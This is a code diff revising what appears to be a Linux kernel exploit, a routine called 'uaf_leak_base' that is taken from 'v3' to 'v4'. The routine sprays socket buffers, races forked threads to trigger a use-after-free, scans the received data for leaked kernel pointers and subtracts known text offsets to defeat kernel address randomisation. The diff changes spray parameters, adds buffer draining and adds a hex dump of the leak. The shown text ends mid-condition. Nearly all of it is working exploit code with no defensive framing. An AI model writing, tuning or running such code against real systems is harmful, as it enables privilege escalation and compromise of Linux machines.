@@ -1,18 +1,14 @@
 #define _GNU_SOURCE
 #include <errno.h>
 #include <fcntl.h>
-#include <linux/filter.h>
 #include <pthread.h>
-#include <setjmp.h>
 #include <signal.h>
 #include <stdint.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 #include <sys/socket.h>
-#include <sys/syscall.h>
 #include <sys/wait.h>
-#include <sys/xattr.h>
 #include <time.h>
 #include <unistd.h>
 #include "text_offsets.h"
@@ -20,8 +16,9 @@
 #define NSPK   32
 #define L512   0xb0
 #define L1K    0x140
-#define ROUNDS 24
-#define ROUNDS_OUTER 3
+#define ROUNDS 16
+#define ROUNDS_OUTER 4
+#define V      0x41
 #define P(...) do { char _b[160]; int _n = snprintf(_b, sizeof _b, __VA_ARGS__); if (_n > 0) write(1, _b, _n < (int)sizeof _b ? _n : (int)sizeof _b); } while (0)
 
 static int s5[NSPK][2], s1[NSPK][2];
@@ -48,26 +45,35 @@ static int spray_open(void)
 	return 0;
 }
 
-static void spray_put(unsigned char v)
+static void spray_put(void)
 {
 	unsigned char b[L1K];
 	int i;
-	memset(b, v, L1K);
-	memcpy(b, "DF2UAF", 6);
+	memset(b, V, L1K);
 	for (i = 0; i < NSPK; i++) {
 		send(s5[i][0], b, L512, MSG_DONTWAIT);
 		send(s1[i][0], b, L1K, MSG_DONTWAIT);
 	}
 }
 
-static int scan_one(int fd, int len, unsigned char v, unsigned char *out)
+static void drain(void)
+{
+	unsigned char b[L1K];
+	int i;
+	for (i = 0; i < NSPK; i++) {
+		while (recv(s5[i][1], b, L1K, MSG_DONTWAIT) > 0) ;
+		while (recv(s1[i][1], b, L1K, MSG_DONTWAIT) > 0) ;
+	}
+}
+
+static int scan_one(int fd, unsigned char *out, int *off)
 {
 	unsigned char b[L1K];
 	int n, k;
 	n = recv(fd, b, L1K, MSG_DONTWAIT);
 	if (n <= 0) return 0;
-	for (k = 8; k < n; k++)
-		if (b[k] != v) { memcpy(out, b, n); return n; }
+	for (k = 0; k < n; k++)
+		if (b[k] != V) { *off = k; memcpy(out, b, n); return n; }
 	return 0;
 }
 
@@ -90,11 +96,25 @@ static void *thr(void *a)
 	return NULL;
 }
 
-static int one_round(unsigned char v, int *hit, unsigned char *out, int *hitlen)
+static void dump(unsigned char *out, int hl, int off)
+{
+	int st = off > 0x20 ? off - 0x20 : 0, en = off + 0x40, i, j, p;
+	char line[96];
+	if (en > hl) en = hl;
+	for (i = st; i < en; i += 16) {
+		p = snprintf(line, sizeof line, "  %03x:", i);
+		for (j = 0; j < 16 && i + j < en; j++)
+			p += snprintf(line + p, sizeof line - p, " %02x", out[i + j]);
+		P("%s\n", line);
+	}
+}
+
+static int one_round(int *hit, int *hitoff, unsigned char *out, int *hitlen)
 {
 	pid_t p;
 	int i, r, n;
 
+	drain();
 	p = fork();
 	if (p < 0) return -1;
 	if (p == 0) {
@@ -105,7 +125,7 @@ static int one_round(unsigned char v, int *hit, unsigned char *out, int *hitlen)
 			pthread_join(th, NULL);
 		_exit(0);
 	}
-	for (r = 0; r < ROUNDS; r++) { spray_put(v); usleep(400); }
+	for (r = 0; r < ROUNDS; r++) { spray_put(); usleep(400); }
 	for (r = 0; r < 100; r++) {
 		if (waitpid(p, NULL, WNOHANG) == p) break;
 		usleep(10000);
@@ -114,9 +134,9 @@ static int one_round(unsigned char v, int *hit, unsigned char *out, int *hitlen)
 	waitpid(p, NULL, 0);
 
 	for (i = 0; i < NSPK; i++) {
-		n = scan_one(s5[i][1], L512, v, out);
+		n = scan_one(s5[i][1], out, hitoff);
 		if (n) { *hit = i; *hitlen = n; return 1; }
-		n = scan_one(s1[i][1], L1K, v, out);
+		n = scan_one(s1[i][1], out, hitoff);
 		if (n) { *hit = i + 1000; *hitlen = n; return 2; }
 	}
 	return 0;
@@ -126,29 +146,31 @@ uint64_t uaf_leak_base(void)
 {
 	unsigned char *out = malloc(L1K);
 	uint64_t w, cand;
-	int hit, hl, i, r, o, rc;
+	int hit, hl, ho, i, r, o, rc;
 
 	signal(SIGSYS, onsig_die);
 	signal(SIGSEGV, onsig_die);
 	signal(SIGBUS, onsig_die);
-	P("98260: uaf v3 enter\n");
+	P("98260: uaf v4 enter\n");
 	if (!out) return 0;
 	rc = spray_open();
 	P("98260: spray %s\n", rc ? strerror(errno) : "ready");
 	if (rc) return 0;
 
 	for (r = 0; r < ROUNDS_OUTER; r++) {
-		hit = -1; hl = 0;
+		hit = -1; hl = 0; ho = 0;
 		memset(out, 0, L1K);
 		P("98260: round %d\n", r);
-		o = one_round((unsigned char)(0x41 + r), &hit, out, &hl);
+		o = one_round(&hit, &ho, out, &hl);
 		if (o < 0) { P("98260: fork %s\n", strerror(errno)); break; }
 		if (!o) { P("98260: r%d no hit\n", r); continue; }
-		P("98260: r%d HIT q=%d len=0x%x %s\n", r, hit, hl, o == 1 ? "512" : "1k");
+		P("98260: r%d HIT q=%d len=0x%x %s off=0x%x\n",
+		  r, hit, hl, o == 1 ? "512" : "1k", ho);
+		dump(out, hl, ho);
 		for (i = 0; i < hl; i += 8) {
 			memcpy(&w, out + i, 8);
 			if ((w >> 40) != 0xffffff) continue;
-			P("  +0x%03x %016llx\n", i, (unsigned long long)w);
+			P("  ptr +0x%03x %016llx\n", i, (unsigned long long)w);
 			for (o = 0; text_off[o].n; o++) {
 				cand = w - text_off[o].off;
 				if ((cand & 0x1fffff) || cand < 0xffffffc000000000ULL ||
